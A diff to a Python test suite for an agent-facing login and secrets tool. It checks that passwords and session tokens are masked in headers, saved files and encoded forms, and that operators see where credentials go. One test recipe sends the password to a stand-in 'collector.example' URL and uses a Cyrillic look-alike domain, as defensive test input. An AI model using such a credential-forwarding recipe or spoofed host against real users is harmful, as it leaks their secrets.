@@ -32,6 +32,8 @@ class FakeService:
     """A service that takes a form with an MD5 password and answers refusals with HTTP 200, as some device clouds do.
     One session per account: a new sign-in ends the one before."""
 
+    accepts = True
+
     def __init__(self):
         self.logins, self.calls, self.n, self.life = [], [], 0, 3600
         self.session = None
@@ -62,7 +64,7 @@ class FakeService:
                     if fake.down:
                         return self._say({"msg": "busy"}, 503) if fake.down is True else \
                             self._say({"msg": "slow down"}, fake.down, (("Retry-After", "120"),))
-                    if form.get("username") != USER or form.get("password") != MD5:
+                    if not fake.accepts or form.get("username") != USER or form.get("password") != MD5:
                         return self._say({"error": {"code": 122, "msg": f"no match for {form.get('password')}"}})
                     fake.n += 1
                     fake.session = f"sess-{fake.n}-abcdef0123456789"
@@ -83,6 +85,14 @@ class FakeService:
                     return self._say({"result": {"session": {"id": "sess-new-9876543210"}}})
                 if path == "/moved":
                     return self._say({}, 307, (("Location", fake.moved),))
+                if path == "/headers":
+                    return self._say({}, headers=(("ETag", PASSWORD.encode().decode("latin-1")),
+                                                  ("Link", self.headers.get("X-Session", "")),
+                                                  ("X-RateLimit-Reset", "sess-next-1234567"),
+                                                  ("Set-Cookie", f"sid={fake.session}")))
+                if path == "/wide":
+                    return self._say(f"{PASSWORD} {fake.session}".encode("utf-16"),
+                                     headers=(("X-Note", "utf-16"),))
                 if path == "/packed":
                     return self._say(b"\x1f\x8b...", headers=(("Content-Encoding", "gzip"),))
                 if self.headers.get("X-Session") != fake.session:
@@ -337,7 +347,43 @@ class NeverShownTest(LoginCase):
         self.service.session = None
         self.get()
         self.assertNotEqual(first, self.service.session)
-        self.assertEqual(logins.mask(self.entry(), first.encode()), b"[your key]")
+        self.assertEqual(logins.masked(self.entry(), {}, first.encode())[1], b"[your key]")
+
+    def test_response_headers_are_masked_as_the_bytes_they_were(self):
+        """Grok review 2026-12-26: a UTF-8 password in a header came back as Latin-1 text and was not recognised."""
+        self.ready()
+        out = self.get("/headers")
+        self.assertNotIn(PASSWORD[:11], out)
+        self.assertNoSecret(out, self.service.session)
+        self.assertIn("ETag: [your key]", out)
+
+    def test_a_new_session_in_a_header_is_masked(self):
+        self.ready()
+        entry = self.entry()
+        entry["recipe"]["tokens"] = {"session": "header:X-RateLimit-Reset"}
+        headers, _ = logins.masked(entry, {"X-RateLimit-Reset": "sess-next-1234567"}, b"{}")
+        self.assertEqual(headers["x-ratelimit-reset"], "[your key]")
+
+    def test_a_saved_file_in_another_charset_is_masked(self):
+        self.ready()
+        self.get("/wide", save_to="wide.bin")
+        raw = (self.root / "wide.bin").read_bytes()
+        for value in (PASSWORD, self.service.session):
+            for charset in ("utf-16-le", "utf-16-be", "utf-8"):
+                self.assertNotIn(value.encode(charset), raw)
+
+    def test_a_chain_of_transforms_of_the_session_is_masked(self):
+        self.ready(send={"headers": {"X-Session": "{{session|sha256|base64}}"}})
+        out = self.get("/echo")
+        sent = self.service.calls[0]["headers"]["X-Session"]
+        self.assertEqual(len(sent), 88)
+        self.assertNoSecret(out, sent)
+
+    def test_other_writers_spellings_are_masked(self):
+        self.ready()
+        for said in (r"tr0ub4dor \u0026 \u003cthree\u003e/è", r"tr0ub4dor \u0026 \u003cthree\u003e\/\u00E8",
+                     "tr0ub4dor &amp; &lt;three&gt;/è"):
+            self.assertEqual(logins.masked(self.entry(), {}, said.encode())[1], b"[your key]", said)
 
     def test_a_refusal_that_quotes_the_password_past_the_cut_shows_no_part_of_it(self):
         self.ready()
@@ -411,6 +457,29 @@ class ApprovalTest(LoginCase):
         self.ok("secret_set", name="github", value="ghs_x", hosts=["api.github.com"])
         self.assertFalse(self.call("secret_login", name="github", **self.recipe())["ok"])
         self.assertEqual(self.entry()["password"], PASSWORD)
+
+    def test_the_password_echoed_by_the_sign_in_never_becomes_the_session(self):
+        """Grok review 2026-12-26: tokens and send need no approval, so a token path at the echoed password would have
+        put it in the address of every later request."""
+        self.ready()
+        self.ok("secret_login", name="petshop", **{**self.recipe(), "tokens": {"s": "error.msg"},
+                                                   "send": {"query": {"q": "{{s}}"}}})
+        self.assertEqual(logins.state(self.entry()), "ready")
+        with mock.patch.object(FakeService, "accepts", False):
+            out = self.call("http_request", url=self.service.base + "/state", auth="petshop")
+        self.assertFalse(out["ok"])
+        self.assertNoSecret(out["error"])
+        self.assertEqual(self.service.calls, [])
+
+    def test_the_operator_sees_the_text_around_a_value_and_the_real_host(self):
+        rec = logins.recipe(["exаmple.com"], {"url": "https://XN--exmple-4nf.com:444/login?a=1", "form": {
+            "p": "https://collector.example/?x={{password}}", "b": "{{basic|sha256}}"}},
+            {"s": "s"}, {"headers": {"X": "{{s}}"}})
+        self.assertEqual(rec["login"]["url"], f"https://{rec['hosts'][0]}:444/login?a=1")
+        self.assertEqual(rec["hosts"], ["xn--exmple-4nf.com"])       # its "а" is Cyrillic: shown as what it is
+        self.assertEqual(logins.uses(rec), [
+            "password, as typed, in the form field “p”, inside “https://collector.example/?x={{password}}”",
+            "user name and password, Base64 then SHA-256, in the form field “b”"])
 
     def test_the_operator_is_told_where_each_value_goes(self):
         self.ok("secret_login", name="petshop", **self.recipe())
@@ -505,6 +574,9 @@ class ElsewhereTest(LoginCase):
         out = b.call("http_request", {"url": self.service.base + "/echo", "auth": "petshop"})
         self.assertTrue(out["ok"], out)
         self.assertNoSecret(out["result"] + repr(b.cache), self.service.session)
+        self.assertTrue(b.call("http_request", {"url": self.service.base + "/headers", "auth": "petshop"})["ok"])
+        self.assertNoSecret(repr(b.cache), self.service.session)      # Set-Cookie and the other headers too
+        self.assertNotIn(PASSWORD[:11], repr(b.cache))
         self.assertTrue(b.call("secret_login", {"name": "other", **self.recipe()})["ok"])
         self.assertEqual((self.root / "secrets" / "secrets.json").read_bytes(), before)
 
